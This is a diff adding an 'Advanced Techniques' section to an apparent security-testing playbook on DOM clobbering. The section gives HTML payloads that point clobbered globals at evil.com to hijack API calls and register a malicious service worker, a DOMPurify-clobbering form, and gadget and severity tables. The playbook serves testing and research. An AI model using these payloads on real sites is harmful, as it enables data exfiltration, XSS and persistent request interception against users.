@@ -109,7 +109,100 @@ Produce a class-specific note with:
 
 Return to the [XSS class](../xss/SKILL.md) for client-side context, then always hand off to [triage validation](../../triage-validation/SKILL.md). Do not expand into XSS exploitation or user-impacting actions in this playbook.
 
+## Advanced Techniques (2024-2025 Research)
+
+### CSP Bypass via DOM Clobbering (PortSwigger Research)
+
+When a strict CSP blocks inline scripts, clobbering can hijack the CSP-allowed script's
+configuration, effectively bypassing CSP without direct script injection:
+
+```html
+<!-- Target code: <script src="/js/app.js"></script> where app.js reads window.config -->
+<!-- Clobber window.config to redirect API calls -->
+<a id="config" href="https://evil.com/api"></a>
+
+<!-- app.js does: fetch(config.apiBase + '/data') -->
+<!-- Now fetches from evil.com instead of legitimate API -->
+```
+
+### Service Worker Hijack via Clobbering (PortSwigger)
+
+If a page registers a service worker using a DOM-readable path:
+
+```html
+<!-- Original: navigator.serviceWorker.register(window.swPath || '/sw.js') -->
+<!-- Clobber swPath to point to attacker-controlled script -->
+<a id="swPath" href="https://evil.com/malicious-sw.js"></a>
+
+<!-- If the service worker scope allows it, attacker gains persistent
+     interception of all requests in that scope -->
+```
+
+### DOMino: Concolic Gadget Detection (USENIX Security 2025, DEF CON 33)
+
+Automated discovery of exploitable DOM clobbering gadgets using concolic execution
+with a symbolic DOM model. Key findings:
+
+- Nearly every major website contains at least one clobberable global
+- Google's client API library had exploitable gadgets (CVE-2024-38354)
+- Common gadget patterns:
+  ```javascript
+  // Pattern 1: Unchecked global as URL
+  var url = window.cdnBase || '/default';  // clobberable
+  var script = document.createElement('script');
+  script.src = url + '/lib.js';  // attacker controls script source
+
+  // Pattern 2: Config object property access
+  var cfg = window.appConfig;  // HTMLElement, not object
+  if (cfg.debug) { eval(cfg.debugCode); }  // toString → href value
+
+  // Pattern 3: Named form collection
+  document.forms.login.action  // form with id=login, clobbers action
+  ```
+
+### Chaining DOM Clobbering with Other Bugs
+
+**IDOR + DOM Clobbering + DOMPurify Bypass** (Intigriti CTF 2026):
+1. IDOR to inject HTML into another user's context
+2. DOM clobbering to override sanitizer configuration
+3. DOMPurify bypass via clobbered `trustedTypes` or `DOMPurify.isSupported`
+
+**DOM Clobbering → Stored XSS Escalation:**
+```html
+<!-- Clobber a sanitizer's allowlist or configuration -->
+<form id="DOMPurify"><input name="isSupported" value=""></form>
+<!-- Now DOMPurify.isSupported is an HTMLInputElement (truthy but not function) -->
+<!-- Sanitizer may fall through to unsanitized path -->
+```
+
+### High-Value Gadget Targets
+
+| Global Pattern | Impact |
+|---|---|
+| `window.config` / `window.settings` | API endpoint hijack → data exfil |
+| `window.cdnBase` / `window.assetPath` | Script source control → XSS |
+| `document.forms[name].action` | Form submission redirect → credential theft |
+| `window.swPath` / service worker URL | Persistent request interception |
+| `window.trustedTypes` / sanitizer cfg | Sanitizer bypass → XSS |
+| `window.analyticsId` | Tracking hijack (lower impact) |
+
+### Severity Assessment
+
+| Finding | Severity |
+|---|---|
+| Clobbering → script source control → XSS | High-Critical |
+| Clobbering → CSP bypass → XSS | High |
+| Clobbering → service worker hijack | High |
+| Clobbering → API redirect → data exfil | Medium-High |
+| Clobbering → form action redirect | Medium |
+| Clobberable global, no reachable sink | Informational |
+
 ## References
 
 - OWASP Web Security Testing Guide: https://owasp.org/www-project-web-security-testing-guide/
 - PortSwigger Web Security Academy: https://portswigger.net/web-security
+- PortSwigger Research, "Bypassing CSP via DOM clobbering"
+- PortSwigger Research, "Hijacking service workers via DOM clobbering"
+- PortSwigger Research, "DOM Clobbering strikes back"
+- USENIX Security 2025, "DOMino Effect: Detecting and Exploiting DOM Clobbering Gadgets"
+- DEF CON 33, "DOMino Effect" (CVE-2024-38354)
